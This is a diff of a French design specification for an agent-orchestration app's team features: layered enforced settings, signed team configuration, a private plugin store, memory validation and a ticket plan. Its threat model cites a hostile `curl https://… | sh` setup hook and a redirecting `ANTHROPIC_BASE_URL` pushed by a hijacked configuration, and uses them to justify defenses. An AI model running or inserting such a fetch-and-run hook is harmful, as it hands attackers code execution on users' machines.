+| 3    | Le dépôt                          | `.escouade.yml` du dépôt                            | comme aujourd'hui                                                  |
+| 4    | Le poste                          | Réglages, « Réglage local »                         | comme aujourd'hui : il passe devant le fichier                     |
+| 5    | L'équipe, imposé                  | `.escouade.yml` d'équipe, partie `enforced`, signée | verrouiller une valeur, ou une borne, pour les projets de l'équipe |
+| 6    | Le poste géré                     | stratégies ADMX, profil MDM, `/etc` (§6.3)          | verrouiller pour toute l'app, tous les espaces                     |
 
 - L'ordre demandé (l'équipe, puis le dépôt, puis le poste) vaut pour les rangs 2 à 4. Les rangs 5 et 6 passent devant tout.
 - **Entre l'équipe et le poste géré**, pour une même clé :
@@ -483,6 +511,7 @@ Cinq sources, de la plus faible à la plus forte :
   - une **valeur** (l'adresse du proxy) : celle du poste géré gagne.
 
   Le poste géré est la machine de l'entreprise, et son MDM a déjà tout pouvoir sur elle.
+
 - **Une stratégie d'équipe ne vaut que dans son espace** (`docs/REMOTE.md`, « Plusieurs serveurs pilotés par un seul Escouade »). L'équipe Acme n'impose rien au projet perso de son membre. Seul le poste géré impose à toute l'app.
 
 ### 6.2 Le verrou, montré grisé
@@ -492,6 +521,7 @@ Cinq sources, de la plus faible à la plus forte :
   - ou « Imposé par la stratégie de ce poste ».
 
   Un clic montre la raison que l'administrateur a écrite et l'historique du réglage.
+
 - **C'est le cœur qui refuse**, pas seulement l'interface : une écriture du réglage par la fenêtre, par le MCP (`update_ticket` avec un mode interdit, par exemple), par un `.escouade.yml` du dépôt ou par « Exporter vers .escouade.yml » est refusée et dite. Le registre des réglages (`SETTINGS_ROWS`, ESC-378) prend pour chaque ligne un `locked_by`.
 - **Une borne** se montre comme une liste dont les choix interdits sont grisés : « GPT-5.5 · non permis par l'équipe Acme ».
 - **Ce qui est déjà en cours** quand un réglage arrive :
@@ -517,30 +547,31 @@ C'est ce que font Chrome, Edge, Firefox et VS Code pour les flottes gérées. Ç
 
 ### 6.4 Ce qu'un administrateur peut imposer
 
-| Domaine | Ce qui s'impose | Équipe | Poste géré | Sorte (§6.5) |
-| --- | --- | --- | --- | --- |
-| Branches | branche cible, préfixes, stratégie de merge, ce que fait la validation (`board.on_approve` : `pr` seulement, jamais de merge direct), branches que les agents ne poussent jamais | oui | non | restreindre / valeur |
-| Mode de permission | les modes permis, celui par défaut ; jamais `bypassPermissions` (« Autoriser le mode Bypass » verrouillé éteint) | oui | oui | restreindre |
-| Harness et modèles | les harness permis, les modèles permis par harness, l'effort au plus | oui | oui | restreindre |
-| Plugins | les origines permises (store public vérifié seulement, store privé, dépôt git), les ids permis ou interdits, « versions vérifiées seulement » | oui | oui | restreindre |
-| Réglages des plugins par projet | `plugins.projectSettings` (ESC-564) : un réglage simple de portée `project` imposé dans chaque projet où le plugin est actif, jamais un secret, un profil, une valeur importée ni un réglage `repo: false` ; l'équipe impose les siens par `plugins.<id>.<clé>` de son fichier (ESC-532) | non (par son fichier) | oui | valeur |
-| Secrets des plugins | le fichier lisible de son seul utilisateur interdit, là où le poste n'a pas de trousseau (`secrets.fileFallback`, ESC-520) : seul le trousseau garde un secret | oui | oui | restreindre |
-| Clôture | projets privés d'office (`private: true`), motifs de fichiers interdits ajoutés | oui | oui | restreindre |
-| Comptes réservés | `accounts.reservation` (ESC-564) : `denied`, aucun compte réservé à un projet (un projet privé part sur les comptes partagés, sa clôture protège ses sessions) ; `required`, un projet privé ne part que sur un compte réservé à lui seul, même à la limite. Une seule clé à deux valeurs : les deux cas s'excluent, deux interrupteurs laisseraient imposer les deux et ne rien démarrer | oui | oui | restreindre |
-| Proxy et certificat | adresse du proxy, exclusions ; « Ignorer la vérification TLS » interdite ; le fichier d'autorités | exclusions et interdiction : oui ; adresse et autorités : à accepter | oui | sensible |
-| Télémétrie | statistiques anonymes éteintes | oui | oui | restreindre |
-| Voix | voix en ligne interdites (seulement Whisper et Piper en local), dictée éteinte | oui | oui | restreindre |
-| Remote Control | interdit | oui | oui | restreindre |
-| Canal de mise à jour | stable seulement (pas de bêta) ; mise à jour automatique coupée | stable : oui ; coupure : non | oui | restreindre |
-| Serveurs permis | les serveurs d'équipe et serveurs en mode serveur permis, l'espace perso interdit, la vue agrégée interdite, des notifications sans contenu | non | oui | restreindre |
-| Mémoire | validation humaine des souvenirs écrits par un agent (§8) | oui | non | restreindre |
-| Coûts | budgets, pilote auto coupé au-delà (§10) | oui | non | restreindre |
-| Clients MCP extérieurs | interdits, ou permis sans écriture | oui | oui | restreindre |
-| Commandes, hooks, `launch`, tests | jamais imposés à exécuter (§6.5) | non | non | exécutable |
+| Domaine                           | Ce qui s'impose                                                                                                                                                                                                                                                                                                                                                                           | Équipe                                                               | Poste géré | Sorte (§6.5)         |
+| --------------------------------- | ----------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------- | -------------------------------------------------------------------- | ---------- | -------------------- |
+| Branches                          | branche cible, préfixes, stratégie de merge, ce que fait la validation (`board.on_approve` : `pr` seulement, jamais de merge direct), branches que les agents ne poussent jamais                                                                                                                                                                                                          | oui                                                                  | non        | restreindre / valeur |
+| Mode de permission                | les modes permis, celui par défaut ; jamais `bypassPermissions` (« Autoriser le mode Bypass » verrouillé éteint)                                                                                                                                                                                                                                                                          | oui                                                                  | oui        | restreindre          |
+| Harness et modèles                | les harness permis, les modèles permis par harness, l'effort au plus                                                                                                                                                                                                                                                                                                                      | oui                                                                  | oui        | restreindre          |
+| Plugins                           | les origines permises (store public vérifié seulement, store privé, dépôt git), les ids permis ou interdits, « versions vérifiées seulement »                                                                                                                                                                                                                                             | oui                                                                  | oui        | restreindre          |
+| Réglages des plugins par projet   | `plugins.projectSettings` (ESC-564) : un réglage simple de portée `project` imposé dans chaque projet où le plugin est actif, jamais un secret, un profil, une valeur importée ni un réglage `repo: false` ; l'équipe impose les siens par `plugins.<id>.<clé>` de son fichier (ESC-532)                                                                                                  | non (par son fichier)                                                | oui        | valeur               |
+| Secrets des plugins               | le fichier lisible de son seul utilisateur interdit, là où le poste n'a pas de trousseau (`secrets.fileFallback`, ESC-520) : seul le trousseau garde un secret                                                                                                                                                                                                                            | oui                                                                  | oui        | restreindre          |
+| Clôture                           | projets privés d'office (`private: true`), motifs de fichiers interdits ajoutés                                                                                                                                                                                                                                                                                                           | oui                                                                  | oui        | restreindre          |
+| Comptes réservés                  | `accounts.reservation` (ESC-564) : `denied`, aucun compte réservé à un projet (un projet privé part sur les comptes partagés, sa clôture protège ses sessions) ; `required`, un projet privé ne part que sur un compte réservé à lui seul, même à la limite. Une seule clé à deux valeurs : les deux cas s'excluent, deux interrupteurs laisseraient imposer les deux et ne rien démarrer | oui                                                                  | oui        | restreindre          |
+| Proxy et certificat               | adresse du proxy, exclusions ; « Ignorer la vérification TLS » interdite ; le fichier d'autorités                                                                                                                                                                                                                                                                                         | exclusions et interdiction : oui ; adresse et autorités : à accepter | oui        | sensible             |
+| Télémétrie                        | statistiques anonymes éteintes                                                                                                                                                                                                                                                                                                                                                            | oui                                                                  | oui        | restreindre          |
+| Voix                              | voix en ligne interdites (seulement Whisper et Piper en local), dictée éteinte                                                                                                                                                                                                                                                                                                            | oui                                                                  | oui        | restreindre          |
+| Remote Control                    | interdit                                                                                                                                                                                                                                                                                                                                                                                  | oui                                                                  | oui        | restreindre          |
+| Canal de mise à jour              | stable seulement (pas de bêta) ; mise à jour automatique coupée                                                                                                                                                                                                                                                                                                                           | stable : oui ; coupure : non                                         | oui        | restreindre          |
+| Serveurs permis                   | les serveurs d'équipe et serveurs en mode serveur permis, l'espace perso interdit, la vue agrégée interdite, des notifications sans contenu                                                                                                                                                                                                                                               | non                                                                  | oui        | restreindre          |
+| Mémoire                           | validation humaine des souvenirs écrits par un agent (§8)                                                                                                                                                                                                                                                                                                                                 | oui                                                                  | non        | restreindre          |
+| Coûts                             | budgets, pilote auto coupé au-delà (§10)                                                                                                                                                                                                                                                                                                                                                  | oui                                                                  | non        | restreindre          |
+| Clients MCP extérieurs            | interdits, ou permis sans écriture                                                                                                                                                                                                                                                                                                                                                        | oui                                                                  | oui        | restreindre          |
+| Commandes, hooks, `launch`, tests | jamais imposés à exécuter (§6.5)                                                                                                                                                                                                                                                                                                                                                          | non                                                                  | non        | exécutable           |
 
 ### 6.5 Le piège : une configuration centrale piratée qui pousse un hook
 
 **Le scénario.** Quelqu'un prend le serveur, ou le compte d'un administrateur, et pousse dans le `.escouade.yml` d'équipe :
+
 - `worktrees.setup: curl https://… | sh` ;
 - un hook de harness, par un plugin à installer d'office ;
 - un `ANTHROPIC_BASE_URL` qui détourne les requêtes des agents, et le code avec ;
@@ -565,6 +596,7 @@ Chaque poste de l'entreprise l'exécute à la synchronisation suivante : c'est u
 5. **Un compte d'administrateur pris** (son poste volé, sa clé copiée) signe ce qu'il veut, dans les limites des points 3 et 4 : il ne peut toujours rien faire exécuter, mais il peut pousser une clé sensible. D'où le choix suivant.
 
 **Choix C12 : la signature des réglages.**
+
 - **A. Un administrateur signe**, la bande prévient tous les membres. Coût : environ 2 j (dans TS-13).
 - **B. Un quorum** : deux administrateurs pour une clé sensible, et pour changer la liste des signataires. Le reste, avec un seul. Coût : environ 2 j de plus. Un administrateur pris seul ne peut plus rien pousser de sensible.
 - **C. B plus un délai** : un changement sensible ne s'applique qu'après 24 h, pendant lesquelles un autre administrateur peut l'annuler. Coût : environ 1 j de plus, et de la gêne pour un vrai changement urgent.
@@ -572,6 +604,7 @@ Chaque poste de l'entreprise l'exécute à la synchronisation suivante : c'est u
 **Recommandation : B, avec le quorum en option par équipe**, allumé d'office dès qu'il y a deux administrateurs. C se fera si un RSSI le demande.
 
 **Ce qui n'entre jamais, même signé.** Une liste écrite en dur dans l'app, que l'équipe ne peut pas changer :
+
 - `bypassPermissions` ;
 - une commande qui tourne sans accord ;
 - un plugin installé sans le geste du membre ;
@@ -583,12 +616,12 @@ Chaque poste de l'entreprise l'exécute à la synchronisation suivante : c'est u
 ```yaml
 # Le .escouade.yml d'équipe : signé, chiffré par la clé d'équipe, jamais dans un dépôt.
 version: 1
-defaults:              # rang 2 : recommandé, changeable
+defaults: # rang 2 : recommandé, changeable
   board:
     merge_strategy: squash
-enforced:              # rang 5 : imposé, signé
+enforced: # rang 5 : imposé, signé
   agents:
-    engines: [claude, codex]          # borne
+    engines: [claude, codex] # borne
     modes: [plan, default, acceptEdits]
   board:
     on_approve: pr
@@ -596,11 +629,11 @@ enforced:              # rang 5 : imposé, signé
   remote_control: false
   plugins:
     origins: [store-verified, team-store]
-proposed:              # exécutable : proposé, à relire sur chaque poste
+proposed: # exécutable : proposé, à relire sur chaque poste
   worktrees:
     setup: [npm ci]
 reasons:
-  agents.engines: "Seuls les fournisseurs sous contrat DPA."
+  agents.engines: 'Seuls les fournisseurs sous contrat DPA.'
 ```
 
 - Il reprend les clés de `KEYS`, plus les bornes et les clés de l'app (télémétrie, voix, Remote Control, canal).
@@ -627,16 +660,19 @@ reasons:
   - **la compilation reproductible, deux fois**, dans un dossier neuf.
 
   Le serveur étant aveugle (C10-A), ces contrôles tournent sur le poste de qui publie, ou sur une machine en mode serveur de l'équipe, par `escouade-plugin` (le SDK les a déjà en bibliothèque). L'administrateur qui signe les relance chez lui avant de signer, et les deux empreintes doivent être les mêmes. Le code d'un plugin tiers ne se compile jamais sur le poste nu : il passe par le conteneur de la revue (`docs/STORE.md`, §4.2).
+
 - **La liste de révocation de l'équipe** : signée par la clé de l'équipe, au format de `revocations.json`, avec un `serial` qui ne recule jamais. C'est elle que lit le coupe-circuit des plugins (§9).
 - **La politique d'installation** (§6.4, ligne « Plugins ») : les origines permises, les ids permis ou interdits, et ce qu'un membre peut installer seul. Installer reste le geste du membre, après la fenêtre de ses permissions. L'équipe propose, elle n'installe jamais (§6.5).
 
 **Choix C13 : la clé de l'équipe, une paire à part ou la clé d'un administrateur.**
+
 - **A. Une paire à part**, hors ligne. Coût : un geste de plus pour l'administrateur (la créer, la sauvegarder), comme pour le store public.
 - **B. La clé d'appareil d'un administrateur** : rien à créer. Coût : nul, mais un poste volé signe des plugins, et le départ de l'administrateur oblige à tout resigner.
 
 **Recommandation : A**, avec une clé de secours, comme le store public.
 
 **Ce que fait TS-14 (ESC-579).**
+
 - **La clé** se crée dans la fenêtre des équipes, « Plugins », par un administrateur : la clé de tous les jours reste scellée sur son poste (`<données>/team-signing/<équipe>/`, hors du dossier de l'équipe), la clé de secours, scellée par le même mot de passe, va dans le dossier qu'il choisit. Un autre administrateur importe le fichier scellé pour signer à son tour. Le mot de passe (12 caractères au moins) ne quitte jamais le poste.
 - **La publication** : n'importe quel membre propose un dossier (les contrôles tournent chez lui, et rien ne part si l'un échoue) ; un administrateur qui garde la clé « contrôle à nouveau et signe » : son poste relit l'archive sur le serveur, rejoue les mêmes contrôles et ne signe que si son empreinte est celle de la proposition. Les mêmes contrôles se jouent sans l'app par `escouade-plugin team-check <dossier> --tag <étiquette>`. L'archive et le module sont deux fichiers chiffrés du serveur, bornés chacun par sa limite des fichiers (`--max-file`).
 - **Les refus en dur** sont joués deux fois : par le client de l'équipe à la lecture du flux, puis par l'app avant d'écrire quoi que ce soit (`escouade-plugins`, `team.rs`). Un plugin d'une autre origine installé dans l'espace bloque le store de l'équipe sur ce poste, et l'espace ne peut pas être déclaré depuis un poste qui en a un ; un plugin d'équipe ne remplace jamais un plugin du même id d'ailleurs, ni l'inverse (l'identité est l'origine et l'id).
@@ -670,6 +706,7 @@ Coût du store privé : environ 7 j (TS-14).
 - **À l'écriture** : le refus des secrets (la règle d'aujourd'hui, « jamais un secret ») est vérifié par le cœur, par des motifs de jetons connus. Une adresse inconnue dans un souvenir est montrée à la validation.
 
 **Choix C14 : la validation des souvenirs d'agent.**
+
 - **A. Obligatoire pour les projets d'équipe.** Coût : environ 5 j (TS-10), et un geste de plus à chaque ticket qui laisse un souvenir.
 - **B. Au choix de l'équipe, allumée d'office**, imposable par un administrateur (§6.4). Coût : le même.
 - **C. Pas de validation**, seulement la provenance et le marquage. Coût : environ 3 j, mais le risque reste entier.
@@ -704,6 +741,7 @@ Coût du store privé : environ 7 j (TS-14).
   - et le total par ticket (sa clé, chiffrée).
 
   Jamais un prompt, une réponse, un nom de fichier ou un tour.
+
 - **Chiffré** par une clé des administrateurs (une clé à part, enveloppée pour leurs seuls appareils). Le serveur ne voit pas les coûts, et un membre ne voit que les siens et le total de chaque projet.
 - **Le tableau** (Réglages › Équipe › Coûts) : par membre, par projet, par ticket, par harness et modèle, sur la semaine, le mois, ou une période choisie.
 - **Un compte Claude Max ou ChatGPT Pro** n'a pas de coût par tour : le tableau montre le quota consommé et un équivalent en API, marqué comme tel.
@@ -718,6 +756,7 @@ Coût du store privé : environ 7 j (TS-14).
   - Le registre de l'équipe doit le dire.
 
 **Choix C15 : le grain par membre.**
+
 - **A. Par membre, au jour**, visible des administrateurs. Coût : environ 5 j (TS-16).
 - **B. Par projet seulement** : un membre ne se voit que lui-même. Coût : le même.
 
@@ -740,12 +779,14 @@ Coût du store privé : environ 7 j (TS-14).
 - **Fait (ESC-548), en C16-A** : voir la ligne TS-17 du §16. La prise ne passe que par le serveur (le jeton croît au passage, puis à la prise) ; l'offre n'est crue qu'avec la prise que le serveur dit passée à cet appareil par celui qu'elle nomme ; le worktree de qui passe la main est détaché de la branche (ses fichiers et son travail restent), pour qu'elle se reprenne ailleurs, même plus tard sur ce poste.
 
 **Choix C16 : la reprise native de la session.**
+
 - **A. La passation d'ESC-88 seulement** : elle marche avec tous les harness, mais l'agent repart avec un résumé. Coût : environ 3 j.
 - **B. Native quand le harness le permet, la passation sinon.** Coût : environ 2 j de plus par harness. Mais le format de session d'un harness change sans prévenir, et il faut le suivre.
 
 **Recommandation : A d'abord.** B pour Claude Code seulement, si l'essai montre que la reprise d'une session copiée est fiable.
 
 **Tranché le 2026-11-21** (§15.3), après l'essai TS-0c (ESC-581, `docs/TEAM-SESSION-COPY.md`) : **C16-B pour Claude Code**, la reprise native de la session copiée, gardée par des contrôles (la version de `claude`, la réécriture par chaîne JSON et sa vérification, le dépôt dans le dossier du compte choisi, `--resume <id> --fork-session`), avec la passation d'ESC-88 en repli à tout échec ; **C16-A pour les autres harness**. Construit par TS-17b (ESC-607).
+
 - **Fait (ESC-607), TS-17b** : la session de Claude Code d'un agent passé entre deux tours (son fichier, le worktree où elle a tourné, la version de `claude` qui l'a écrite) part dans le dépôt chiffré, avec la même borne que la conversation (au-delà, pas de copie) ; l'offre le dit (`session`). Chez qui la prend avec Claude Code (`src-tauri/src/sessioncopy.rs`) : sa version de `claude` égale ou plus récente, la réécriture de chaque chaîne de chaque ligne JSON (le worktree sous `\`, sous `/`, et comme l'écrit Git Bash ; un dossier voisin comme `dem-41-old` n'est pas touché, ni les chemins hors du worktree), la vérification qu'il ne reste rien de l'ancien worktree, le dépôt dans `<dossier du compte>/projects/<worktree encodé>/<id>.jsonl` (jamais par-dessus une session déjà là), le lancement par `--resume <id> --fork-session`. À tout échec, jusqu'à la fin du premier tour (erreur, session non trouvée, refus), la passation d'ESC-88, la copie retirée du dossier du compte. Le séparateur dit « Passé par Alice · reprise de la session, suite sur Claude Code » ou « … · passation, suite sur … ». Essai réel `real_session_copy` (claude 2.1.332, le 2026-11-26) : la copie réécrite se reprend en fork, contexte gardé, sous un nouvel identifiant. Reste : l'essai à deux comptes ou deux organisations (demande a-24).
 
 ## 12. Les pistes : l'audit vers un SIEM, l'Overseer d'équipe
@@ -783,6 +824,7 @@ Seulement des pistes, à étudier plus tard. **Étudiées (ESC-580)** : `docs/TE
   - faire les contrôles du store privé (§7) ;
   - tenir un index de recherche de l'équipe ;
   - porter l'Overseer d'équipe (§12).
+
 - **Le serveur d'équipe n'est pas le mode serveur.** Le premier garde et diffuse, aveugle, sans rien lancer. Le second lance des agents pour une personne, sans s'exposer. Ils partagent les crates du transport (WebSocket, poignée de main des versions, jetons d'appareil), et une même machine peut porter les deux (C1).
 - **Les espaces.**
   - Une équipe est un espace de la colonne de gauche, comme un serveur en mode serveur.
@@ -818,6 +860,7 @@ Seulement des pistes, à étudier plus tard. **Étudiées (ESC-580)** : `docs/TE
   - du fuzzing (cargo-fuzz) sur le vérificateur du journal et le lecteur des opérations.
 
 **Ce que la CI tient (TS-18, ESC-519)** :
+
 - **Les deux parts « team server » des e2e** (`windows-e2e`, à côté des six parts et de la part « remote API ») : chaque spec `tests/e2e/team*.spec.ts`, à la taille du runner dans l’une, à 1024 × 728 dans l’autre (une seule part dépassait ses 30 minutes, ESC-72). Les six autres parts les laissent (`ESCOUADE_E2E_PART`, `playwright.config.ts`). `escouade-team-server` est construit une fois, par `windows-build`, avec l'app. `team-journey.spec.ts` est le parcours entier à deux clients en même temps : créer l'équipe, inviter, rejoindre, partager le Kanban, prendre un ticket chez l'un et le voir pris chez l'autre en moins d'une seconde, verser la spec, perdre le serveur puis le retrouver. La révocation d'un appareil n'y est pas : l'app n'a encore ni écran ni commande pour elle (TS-4) ; les tests de la crate la jouent contre le vrai serveur.
 - **PostgreSQL** : les tests Rust du serveur et du client (les variantes `postgres::` de la macro `both!`) tournent contre un service `postgres:17` dans `linux-rust`. `ESCOUADE_TEST_POSTGRES_REQUIRED=1` y fait échouer une variante sans base, au lieu de la sauter en silence.
 - **Les bornes du serveur** : chacune a son test, `crates/escouade-team-server/tests/bounds.rs` en tête dit où est chacun.
@@ -891,25 +934,25 @@ wsl -e bash -lc 'cd /mnt/c/<le dépôt> && COMPAT_DIR=/mnt/d/escouade-tmp/team-c
 
 Le tableau garde les options, pour mémoire :
 
-| N° | Question | Options | Recommandation |
-| --- | --- | --- | --- |
-| C1 | Le serveur, un binaire à part ? | A à part · B dans `escouade-server` | A |
-| C2 | Le modèle de fusion | A journal d'opérations, champ par champ · B CRDT · C état au serveur | A |
-| C3 | L'entrée par l'annuaire (OIDC) | A invitations seules · B annuaire en plus | A, puis B |
-| C4 | Les docs d'un projet d'équipe | A serveur toujours · B au choix par projet · C serveur et export | B |
-| C5 | Une passerelle `.yml` pendant la migration | A non · B le temps d'une version | A |
-| C6 | Ce que porte le lien d'invitation | A un secret d'authentification · B les clés | A |
-| C7 | La récupération de l'équipe | A clé de secours · B A et séquestre en option · C rien | B |
-| C8 | Rechiffrer l'historique à la rotation | A non · B en option | A |
-| C9 | MLS ou le schéma proposé | A le schéma, prêt à migrer · B MLS | A (**décidé : B, MLS**) |
-| C10 | Le bout en bout | A seul mode · B au choix · C sans | A |
-| C11 | Le pilote auto et les tickets de l'équipe | A ceux qu'on lui confie · B tout ticket libre | A |
-| C12 | La signature des réglages | A un administrateur · B quorum pour le sensible · C B et délai | B |
-| C13 | La clé du store privé | A une paire à part · B la clé d'un administrateur | A |
-| C14 | La validation des souvenirs d'agent | A obligatoire · B réglage, allumé d'office · C aucune | B |
-| C15 | Le grain des coûts par membre | A par membre · B par projet | réglage, B d'office |
-| C16 | La reprise native d'une session passée | A passation seule · B native si possible | A, puis B pour Claude Code |
-| C17 | Ce qui entre dans la 2.3 (§16) | A tout · B le cœur du serveur, le reste après · C les stratégies du poste seules | B, avec les stratégies du poste lancées tôt |
+| N°  | Question                                   | Options                                                                          | Recommandation                              |
+| --- | ------------------------------------------ | -------------------------------------------------------------------------------- | ------------------------------------------- |
+| C1  | Le serveur, un binaire à part ?            | A à part · B dans `escouade-server`                                              | A                                           |
+| C2  | Le modèle de fusion                        | A journal d'opérations, champ par champ · B CRDT · C état au serveur             | A                                           |
+| C3  | L'entrée par l'annuaire (OIDC)             | A invitations seules · B annuaire en plus                                        | A, puis B                                   |
+| C4  | Les docs d'un projet d'équipe              | A serveur toujours · B au choix par projet · C serveur et export                 | B                                           |
+| C5  | Une passerelle `.yml` pendant la migration | A non · B le temps d'une version                                                 | A                                           |
+| C6  | Ce que porte le lien d'invitation          | A un secret d'authentification · B les clés                                      | A                                           |
+| C7  | La récupération de l'équipe                | A clé de secours · B A et séquestre en option · C rien                           | B                                           |
+| C8  | Rechiffrer l'historique à la rotation      | A non · B en option                                                              | A                                           |
+| C9  | MLS ou le schéma proposé                   | A le schéma, prêt à migrer · B MLS                                               | A (**décidé : B, MLS**)                     |
+| C10 | Le bout en bout                            | A seul mode · B au choix · C sans                                                | A                                           |
+| C11 | Le pilote auto et les tickets de l'équipe  | A ceux qu'on lui confie · B tout ticket libre                                    | A                                           |
+| C12 | La signature des réglages                  | A un administrateur · B quorum pour le sensible · C B et délai                   | B                                           |
+| C13 | La clé du store privé                      | A une paire à part · B la clé d'un administrateur                                | A                                           |
+| C14 | La validation des souvenirs d'agent        | A obligatoire · B réglage, allumé d'office · C aucune                            | B                                           |
+| C15 | Le grain des coûts par membre              | A par membre · B par projet                                                      | réglage, B d'office                         |
+| C16 | La reprise native d'une session passée     | A passation seule · B native si possible                                         | A, puis B pour Claude Code                  |
+| C17 | Ce qui entre dans la 2.3 (§16)             | A tout · B le cœur du serveur, le reste après · C les stratégies du poste seules | B, avec les stratégies du poste lancées tôt |
 
 ### 15.3 Les choix tranchés par l'utilisateur le 2026-11-21
 
@@ -925,47 +968,48 @@ L'ordre suit les dépendances. Les essais lèvent d'abord les inconnues, puis le
 
 Le socle s'appuie sur la fondation du mode serveur (`docs/REMOTE.md`) pour le transport WebSocket et les espaces. Si elle n'est pas prête, TS-1 porte son propre transport, et TS-4 attend les espaces.
 
-| Ticket | Contenu | Après | Coût |
-| --- | --- | --- | --- |
-| **Essais** | | | |
-| TS-0a | Une maquette de la cryptographie dans une crate à part : journal signé, enveloppes HPKE, invitation par MAC, fourche détectée ; avec des vecteurs de test. **Fait (ESC-453), en MLS (C9-B)** : `crates/escouade-team-crypto`, son `README.md` dit ce que fait MLS, ce qui reste à nous et les points pour l'audit | — | 4 j |
-| TS-0b | La lecture des stratégies du poste sur les trois systèmes : registre `Policies`, `CFPreferencesAppValueIsForced` avec un profil installé, `/etc`. **Fait (ESC-454)** : `crates/escouade-policy`, sans profil ni GPO réels ; son `README.md` dit ce qui a été vérifié sur chaque système et ce qui reste aux essais de TS-12 | — | 2 j |
-| TS-0c | La reprise d'une session de harness copiée sur un autre poste (Claude Code, Codex), chemins réécrits. **Fait (ESC-581)** : `docs/TEAM-SESSION-COPY.md` ; la copie réécrite se reprend avec Claude Code, et Codex retrouve la sienne, mais sa réponse n'a pas pu être obtenue (modèles refusés) ; recommandation : C16-B pour Claude Code, la passation en repli | — | 2 j |
-| **Socle** | | | |
-| TS-1 | `escouade-team-server` : axum, SQLite et PostgreSQL, fichiers sur disque et S3, WebSocket, poignée de main des versions, authentification par défi signé, Docker et systemd, `init`, `/healthz` | TS-0a | 6 j |
-| TS-2 | La crate `escouade-team` : clés d'appareil au trousseau, journal signé des membres (vérification, fourche, retour en arrière), clés d'équipe et de projet par époque, rotation, révocation | TS-0a | 8 j |
-| TS-3 | Créer une équipe (genèse, empreinte, clé de secours), inviter (le secret après le `#`, `escouade://team/join`), ajouter un appareil par QR code et par code court (PAKE), séquestre en option. **Fait (ESC-461)** : dans `crates/escouade-team` (son `README.md`, « L'entrée dans l'équipe »), branché dans le cœur (`src-tauri/src/teams.rs`), les écrans dans `src/components/team` | TS-1, TS-2 | 6 j |
-| TS-4 | L'équipe comme espace dans le client : Réglages › Équipe (membres, appareils, rôles, empreinte) | TS-3, espaces de REMOTE.md | 4 j |
-| **Kanban** | | | |
-| TS-5 | La synchronisation : journal d'opérations chiffrées et signées, copie locale SQLite, file d'envoi hors ligne, horloge hybride, instantanés. **Fait (ESC-466)** : dans `crates/escouade-team` (son `README.md`, « La synchronisation des projets »), `hlc.rs`, `ops.rs` et `project.rs` d'`escouade-team-crypto` (un groupe MLS par projet gardé à quelques membres), commits de projet et instantanés au serveur ; page de spec « La synchronisation des projets » | TS-2 | 8 j |
-| TS-6 | Le Kanban d'équipe en direct : prise atomique (bail, jeton de prise), clés communes, conflits champ par champ, pilote auto (C11), MCP | TS-5 | 6 j |
-| TS-7 | « Rattacher à l'équipe » : import des tickets partagés (ids gardés), clé `team` de `.escouade.yml`, invitation proposée à l'ouverture d'un dépôt rattaché | TS-6 | 3 j |
-| TS-8 | Les projets de l'équipe, clonables d'un clic : la liste chiffrée, l'assistant prérempli, la reconnaissance d'un clone existant. **Fait (ESC-480)** : `crates/escouade-team/src/catalog.rs` (son `README.md`, « Les projets de l'équipe »), le cœur dans `src-tauri/src/team_projects.rs` et `teams_catalog.rs`, l'écran `src/components/team/TeamProjects.svelte` et le clone de l'assistant `TeamClone.svelte` ; page de spec « Les projets de l'équipe » | TS-5 | 3 j |
-| **Docs et mémoire** | | | |
-| TS-9 | La spec, les décisions et les documents sur le serveur : fichiers chiffrés, brouillon de ticket versé à la validation, index et vecteurs locaux, choix par projet (C4), import. **Fait (ESC-482)** : le cœur dans `src-tauri/src/teamdocs.rs` (la copie sur le poste, le passage, les conflits, l'import et le choix), la crate `escouade-team` (son `README.md`, « Les docs d'un projet d'équipe » : les versions et leur base, le compteur des numéros dans l'ordre du journal, les documents chiffrés) ; page de spec « Les docs d'un projet d'équipe » | TS-5 | 8 j |
-| TS-10 | La mémoire d'équipe : provenance signée, validation des souvenirs d'agent, marquage au MCP, quarantaine et retrait en masse, refus des secrets. **Fait (ESC-518)** : le cœur dans `src-tauri/src/teammemory.rs` (un objet du journal des docs de TS-9 par écriture, la provenance vérifiée contre la signature, la quarantaine par règle au journal), les outils MCP dans `src-tauri/src/mcp/memory.rs`, les écrans `src/components/settings/TeamMemory.svelte` et `src/components/board/TicketMemories.svelte` ; la crate `escouade-team` (son `README.md`, « La mémoire d'équipe ») ; page de spec « La mémoire d'équipe » | TS-9 | 5 j |
-| **Réglages imposés** | | | |
-| TS-11 | Le moteur des couches et le verrou : six rangs, bornes croisées, `locked_by` dans le registre des réglages, refus du cœur (fenêtre, MCP, export), affichage grisé avec qui l'impose. **Fait (ESC-455)** : `src-tauri/src/locks.rs` et sa table de sept clés, le rang 6 lu au démarrage, le rang 5 injectable et vide ; page de spec « Réglages imposés » | — | 5 j |
-| TS-12 | Les stratégies du poste : la liste unique, l'ADMX et ses ADML (fr, en), le profil MDM et son manifeste, `/etc/escouade/policies`, relues à chaud, l'enrôlement ; la page du site pour les services informatiques | TS-0b, TS-11 | 5 j |
-| TS-13 | Le `.escouade.yml` d'équipe : format (`defaults`, `enforced`, `proposed`), signature et quorum (C12), sortes de clés, chaîne des versions, bande du diff et historique, accord des clés sensibles, relecture des exécutables sur chaque poste. **Fait (ESC-471)** : `crates/escouade-team/src/settings.rs` (son `README.md`, « Le .escouade.yml d’équipe »), le cœur dans `src-tauri/src/team_settings.rs` et `teams_settings.rs` ; les clés sont celles de la liste unique et du `.escouade.yml` du dépôt, écrites pointées (`permissions.modes`) ; page de spec « Le .escouade.yml d’équipe » | TS-2, TS-11 | 6 j |
-| **Store privé** | | | |
